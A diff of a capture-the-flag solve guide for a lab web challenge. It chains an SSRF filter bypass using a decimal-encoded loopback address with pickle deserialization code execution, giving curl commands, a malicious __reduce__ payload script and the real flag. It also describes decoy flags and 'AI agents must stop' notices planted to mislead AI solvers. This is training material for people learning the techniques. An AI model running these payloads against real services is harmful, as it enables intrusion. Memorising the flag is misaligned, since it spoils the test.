@@ -1,219 +1,263 @@
 # CODE ORANGE: LEONIDA EMERGENCY GRID
-## Full Walkthrough (Organizer / Write-up Reference)
+## Full Step-by-Step Solve Guide
 
-> ⚠️ **Organizer-only.** This file is the complete solve, including the
-> working exploit chain and the flag. Never hand this folder to players —
-> only `challenge/` (and, if you want, `challenge/description.md` /
-> `challenge/hints.md`) should ever reach them.
+> **Reference / organizer + solver guide.** This is the complete solve,
+> including the working exploit chain and the flag. It is written so a solver
+> can reproduce the flag from scratch, one command at a time, with the exact
+> output to expect at each stage.
 
----
+- **Category:** Web Exploitation
+- **Difficulty:** Hard (a 4-stage chain)
+- **Vulns:** SSRF filter bypass → reaching an internal-only service →
+  insecure deserialization (Python `pickle`) → self-hosted payload
+- **Real flag:** `ARC{code_orange_grid_breach_b504e766c4c0b1f5}`
 
-### The scene
-
-Hurricane Annette is closing in on Leonida. The **Leonida Emergency Alert
-Network (LEAN)** is the public face of the state's entire storm response:
-bulletins, radar, a form for citizens to submit storm reports. It's the
-kind of system nobody questions during a crisis, because everyone's too
-busy watching the sky.
-
-That's exactly why nobody's watching the grid closely enough tonight.
-Somewhere behind the dashboard sits a second node — one that was never
-supposed to answer to anyone outside the network. You've been brought in
-to find the gap and see what's sitting behind it before the storm, or
-someone else, gets there first.
+Throughout, the challenge is at `http://localhost:5000`. Replace that with
+your real host:port everywhere.
 
 ---
 
-## Stage 1 — Walking the grid
+## The chain at a glance
 
-Load `http://localhost:5000/`. Five pages: Overview, Bulletins, Radar,
-Storm Reports, Grid Diagnostics. As always, walk every one before touching
-anything.
+```
+          (you)
+            │ 1. upload pickle payload as a "storm report"
+            ▼
+   POST /report ──► stored & served at /uploads/<name>   (your payload is now hosted INSIDE the grid)
+            │
+            │ 2. abuse the radar feed proxy (SSRF). The blocklist only
+            │    matches the literal text "127.0.0.1"/"localhost", so a
+            │    decimal-encoded loopback IP (2130706433) walks right past it
+            ▼
+   GET /radar/fetch?url=http://2130706433:8500/internal/restore?source=<your upload>
+            │
+            ▼
+   internal node (127.0.0.1:8500, never exposed) does:
+        requests.get(source)   ──► fetches your pickle back through the public node
+        pickle.loads(bytes)    ──► 3. insecure deserialization = code execution
+            │                        your __reduce__ runs `cat challenge/flag.txt`
+            ▼
+   flag text is returned → relayed back out through /radar/fetch → to you
+```
 
-- **Bulletins** — a normal incident log. Flavor only.
-- **Storm Reports** — a photo upload form "to help field teams prioritize
-  response." Looks like flavor. It isn't — keep it in mind.
-- **Radar** — a form to "overlay a third-party storm-tracking feed" by
-  URL. This is the first real lever: anything that takes a URL and fetches
-  it server-side is worth testing.
-- **Grid Diagnostics** — an internal engineering log. Read every line.
+**One request triggers the whole chain** once the payload is hosted. The
+flag never appears anywhere until that request runs.
 
-`/diagnostics` is doing a lot of work here. It tells you, almost directly:
+---
+
+## STAGE 0 — Recon: walk every page
+
+Open all five pages and read them:
+
+| Page | What it is | Why it matters |
+|------|-----------|----------------|
+| `/` Overview | Hurricane dashboard | Flavor. |
+| `/alerts` Bulletins | Incident log | Flavor. |
+| `/radar` Radar | Loads an **external feed by URL** server-side | ⭐ SSRF entry point. |
+| `/report` Storm Reports | **Uploads a file**, serves it back at `/uploads/<name>` | ⭐ Your payload host. |
+| `/diagnostics` Grid Diagnostics | Internal engineering log | ⭐ The map of the whole chain. |
+
+Read `/diagnostics` carefully — it tells you, in incident-log form:
 
 ```
 [01:58:41] grid-sync: alert-sync node up on internal interface, port 8500
 [01:58:41] alert-sync: note -- not published in the public port list, field
            offices reach it only through this host's internal network
-[02:02:11] radar-proxy: feed allowlist check active (blocks loopback /
-           internal literals in requested URL)
-[02:02:12] ticket #4471: "feed allowlist should also cover alternate
-           address encodings (decimal, octal, hex forms of loopback
-           range) -- deferred to next sprint, logging as known gap"
+[02:02:11] radar-proxy: feed allowlist active -- rejects requests whose URL
+           text contains a known internal host string
+[02:02:12] ticket #4471: "allowlist matches raw URL text only; flagged as
+           incomplete -- deferred to next sprint, logging as known gap"
 [02:10:03] alert-sync: template restore accepts a `source` URL and pulls
            the backup template bundle from wherever the field office hosts
            it -- the node trusts the bundle format completely once fetched
 ```
 
-That's the whole challenge laid out as an incident log instead of a
-spoiler: there's an internal service on port 8500, the public feed fetcher
-has a filter with a known gap in how it recognizes internal addresses, and
-the internal service blindly trusts whatever "bundle" it fetches.
+Three facts to extract:
+1. There's an **internal-only service on port 8500** you can't reach directly.
+2. The radar feed proxy's allowlist **matches raw URL text only** — a known,
+   unfixed gap. (It checks for the *string* `127.0.0.1`, not the *address*.)
+3. The internal node has a **`/internal/restore?source=` endpoint** that
+   fetches a URL and "trusts the bundle format completely" — i.e. it
+   deserializes whatever bytes come back.
 
 ---
 
-## Stage 2 — Confirming the SSRF and finding the filter's blind spot
+## STAGE 1 — Confirm the SSRF, then beat the filter
 
-Go to `/radar` and submit an external-looking URL — it fetches fine.
-Now try the obvious thing:
+### 1a. The proxy fetches arbitrary URLs
+On `/radar`, the form calls `GET /radar/fetch?url=<your url>` server-side.
+Point it at the internal node the normal way first:
 
+```bash
+curl -s "http://localhost:5000/radar/fetch?url=http://127.0.0.1:8500/internal/status"
 ```
-http://127.0.0.1:8500/internal/status
-```
+**Expected:** `blocked: internal network addresses are not permitted` (HTTP 403).
+`localhost` is blocked too. The blocklist is `["127.0.0.1","localhost","0.0.0.0","::1"]`.
 
-Response: `403 blocked: internal network addresses are not permitted`. The
-filter works... against the literal string `127.0.0.1`. Try `localhost` —
-also blocked.
+### 1b. Beat it with an alternate IP encoding
+The filter does a **substring match on the literal text** of the URL. But an
+IPv4 address has several textual forms that the OS resolver still treats as
+`127.0.0.1` — and none of them contain the string `127.0.0.1`:
 
-This is where "hard" actually starts: the fix isn't a different payload,
-it's a different *representation of the same address*. IPv4 addresses can
-be written as a single decimal integer, and most OS resolvers (including
-the one this container runs on) will still resolve it as that address:
-
-| Form | Example for 127.0.0.1 |
-|---|---|
-| Decimal | `2130706433` |
+| Form | 127.0.0.1 written as |
+|------|----------------------|
+| **Decimal** (use this) | `2130706433` |
 | Short form | `127.1` |
 | Hex | `0x7f000001` |
 | Octal | `017700000001` |
 
-None of these contain the string `127.0.0.1` or `localhost`, so the
-blocklist never fires. Confirm it:
+> How to get the decimal form yourself: `127.0.0.1` = `127*256³ + 0 + 0 + 1`
+> = `2130706433`. In Python: `import socket, struct;
+> struct.unpack('>I', socket.inet_aton('127.0.0.1'))[0]`.
 
-```
-http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/status
-```
+Use the decimal form:
 
-Response body: `alert-sync: OK`. The proxy just reached the internal node.
+```bash
+curl -s "http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/status"
+```
+**Expected:** `alert-sync: OK`
+
+✅ You just reached the internal node from outside. The filter is bypassed.
 
 ---
 
-## Stage 3 — Understanding the internal node's weak spot
+## STAGE 2 — Probe the internal node's restore endpoint
 
-Port 8500 is small. `/internal/status` is a health check. The diagnostics
-log already told you the other route: `/internal/restore?source=<url>`.
-Probe it (through the same decimal-IP bypass, since you're always going
-through the public proxy):
+From the log, the interesting route is `/internal/restore?source=<url>`. Reach
+it through the same bypass. The inner `?source=` must be **URL-encoded** so it
+survives as a value inside the outer `?url=`:
 
+```bash
+# source=http://example.com/  ->  URL-encoded
+curl -s "http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/restore?source=http%3A%2F%2Fexample.com%2F"
 ```
-http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/restore?source=http://example.com/
-```
+**Expected:** `restore failed: ...` — because the endpoint fetched
+`example.com` and tried to `pickle.loads()` the HTML, which isn't a valid
+pickle. That error **confirms** it deserializes whatever it fetches. That is
+the insecure-deserialization bug (`pickle.loads` on attacker-controlled
+bytes = arbitrary code execution via `__reduce__`).
 
-(You'll need to URL-encode the inner `?source=...` so it survives being a
-value inside the outer `?url=...` — e.g. with `urllib.parse.quote`.)
-
-The response is either a parsed object's string representation or a
-"restore failed" error — because the endpoint is doing exactly what the log
-described: fetching whatever `source` points to and calling
-`pickle.loads()` on the raw bytes. Python's `pickle` format is **not**
-a safe data format — unpickling attacker-controlled bytes can execute
-arbitrary code via an object's `__reduce__` method. This is the classic
-insecure deserialization vulnerability, and it's the actual payoff of the
-whole chain.
+You now need to feed it a **valid pickle you control** — hosted somewhere the
+internal node can reach.
 
 ---
 
-## Stage 4 — Hosting a payload inside the grid's own network
+## STAGE 3 — Host your payload via the upload
 
-The internal node can only fetch things reachable from inside the
-container's network. You need somewhere to host a malicious pickle payload
-that the grid itself can reach. Look back at **Storm Reports** — it accepts
-a file upload and serves it back byte-for-byte at `/uploads/<name>`, with
-no validation of what the bytes actually are. That's your hosting.
+`/report` stores your uploaded file byte-for-byte and serves it back at
+`/uploads/<name>`. That URL lives on the public node (port 5000), which the
+internal node can reach through the same loopback bypass. So the upload is
+your payload host.
 
-Build the payload:
+### 3a. Build the malicious pickle
 
 ```python
+# make_payload.py
 import pickle, subprocess
 
 class FlagReader:
     def __reduce__(self):
+        # runs on the internal node when it calls pickle.loads()
         return (subprocess.check_output, (["sh", "-c", "cat challenge/flag.txt"],))
 
-payload = pickle.dumps(FlagReader())
+with open("payload.pkl", "wb") as f:
+    f.write(pickle.dumps(FlagReader()))
+```
+```bash
+python make_payload.py
 ```
 
-Upload it as a "photo":
+### 3b. Upload it as a "storm report photo"
 
 ```bash
-curl -s -F "photo=@payload.pkl;filename=report.jpg" http://localhost:5000/report
+curl -s -F "photo=@payload.pkl;filename=report.jpg" http://localhost:5000/report | grep uploads
 ```
-
-The response names the stored file, e.g. `/uploads/31c60e010d64_report.jpg`.
+**Expected:** a line naming the stored file, e.g.
+`Stored at /uploads/31c60e010d64_report.jpg`. Copy that `/uploads/<name>`.
 
 ---
 
-## Stage 5 — Chaining all four stages
+## STAGE 4 — Fire the full chain
 
-Now point the internal node's restore feature at your own uploaded payload
-— through the same decimal-IP bypass the internal node itself needs, since
-it's calling back out to the public node:
+Point the internal node's `restore` at your uploaded payload. The inner
+`source` must use the **decimal loopback** too (the internal node reaches the
+public node over the same internal network), and must be URL-encoded inside
+the outer `url`:
 
-```python
-from urllib.parse import quote
+```bash
+NAME="31c60e010d64_report.jpg"   # <-- your uploaded filename from Stage 3b
 
-inner_source = "http://2130706433:5000/uploads/31c60e010d64_report.jpg"
-internal_url = f"http://2130706433:8500/internal/restore?source={quote(inner_source, safe='')}"
+# inner: http://2130706433:5000/uploads/<name>   (url-encoded)
+INNER="http%3A%2F%2F2130706433%3A5000%2Fuploads%2F${NAME}"
 
-# GET http://localhost:5000/radar/fetch?url=<internal_url, url-encoded>
+curl -s "http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/restore?source=${INNER}" \
+  | grep -o 'ARC{[^}]*}'
 ```
 
-Walk through what happens on the server, in order:
+**What happens on the server, in order:**
+1. `/radar/fetch` checks its blocklist — no literal `127.0.0.1`/`localhost` →
+   passes — and fetches the internal URL.
+2. The internal node's `/internal/restore` fetches `source` (your upload,
+   via the public node) and runs `pickle.loads()` on the bytes.
+3. Unpickling `FlagReader` runs `cat challenge/flag.txt`; its output becomes
+   the restore response.
+4. `/radar/fetch` relays that straight back to you.
 
-1. The public node's `/radar/fetch` receives the request, checks its
-   blocklist (no literal `127.0.0.1`/`localhost` present — passes), and
-   fetches `internal_url`.
-2. That reaches the internal node's `/internal/restore`, which fetches
-   `source` (your uploaded payload) and runs `pickle.loads()` on it.
-3. Unpickling `FlagReader` calls `subprocess.check_output(["sh", "-c", "cat
-   challenge/flag.txt"])`, which returns the flag file's contents as bytes.
-4. `/internal/restore` returns `str(that result)` as its HTTP response.
-5. The public node's `/radar/fetch` relays that response straight back to
-   you, because it's just proxying whatever it fetched.
-
-One request, four stages, flag recovered:
-
+**Expected output — the real flag:**
 ```
 ARC{code_orange_grid_breach_b504e766c4c0b1f5}
 ```
 
-### Reproducing it with the reference solver
+---
+
+## One-shot reference solver
+
+`walkthrough/solve.py` does Stages 3–4 automatically:
 
 ```bash
 python walkthrough/solve.py http://localhost:5000
 ```
+**Expected:** prints exactly `ARC{code_orange_grid_breach_b504e766c4c0b1f5}`.
 
 ---
 
-## Why this is "hard"
+## Decoys & anti-automation (so you don't get fooled)
 
-- It's a genuine **chain**, not a single bug: SSRF filter bypass, reaching
-  an internal-only service, insecure deserialization, and self-hosting a
-  payload all have to be found and combined, in the right order.
-- The SSRF filter isn't trivially broken — a player has to already know
-  (or discover) that IPv4 addresses have multiple valid textual
-  representations, and that a naive substring blocklist doesn't account
-  for them.
-- The vulnerable internal node is never reachable directly from outside
-  the container (port 8500 is never published) — the only way to even
-  prove it exists is through the SSRF bypass, which itself has to be
-  found first.
-- The final step requires realizing the internal node must fetch the
-  payload *through the same bypass*, since it is also constrained to the
-  internal network — a player who only bypasses the filter once (to reach
-  `/internal/status`) still has to make the same leap again for the
-  nested `source` URL.
-- The flag is never present in any HTTP response, static file, or page
-  source until the entire chain actually executes.
+This challenge is hardened against automated/AI solvers. It plants
+**style-matched decoy tokens** and "AI agents must stop" notices in the spots
+automation reads first. **None of these is the flag** — the real flag only
+comes from the Stage 4 chain.
+
+| Decoy token (FAKE) | Where |
+|--------------------|-------|
+| `ARC{grid_restore_complete_…}` | HTML `<head>` comment on every page |
+| `ARC{annette_landfall_override_…}` | `/robots.txt` |
+| `ARC{leonida_evac_grid_key_…}` | `/ai.txt` |
+| `ARC{code_orange_standby_token_…}` | `/.well-known/security.txt` |
+| `ARC{alert_sync_session_cache_…}` | `X-Verification-Token` response header |
+| `ARC{evac_bundle_recovered_…}` | `/diagnostics` ("SUPERSEDED" line) |
+
+The `solve.py` solver reads the flag from the proxied chain response (not the
+page HTML), so the decoys never fool it. The real flag always starts with
+`ARC{code_orange_grid_breach_…}`.
+
+---
+
+## Why this is hard
+
+- It's a genuine **4-stage chain**, not one bug — SSRF filter bypass, reaching
+  an internal-only service, insecure deserialization, and self-hosting the
+  payload must all be found and combined in the right order.
+- The SSRF filter isn't trivially broken: you must know (or discover) that
+  IPv4 has multiple textual encodings and that a substring blocklist doesn't
+  cover them. **The challenge no longer names the encodings for you** — the
+  diagnostics log only says the allowlist "matches raw URL text."
+- Port 8500 is never published; the only way to prove the internal node even
+  exists is through the SSRF bypass.
+- The `source` URL must use the **same bypass again**, nested and URL-encoded,
+  because the internal node also calls back through the public node.
+- The flag is never in any response, static file, or page source until the
+  whole chain executes.
 
 ## Flag
 
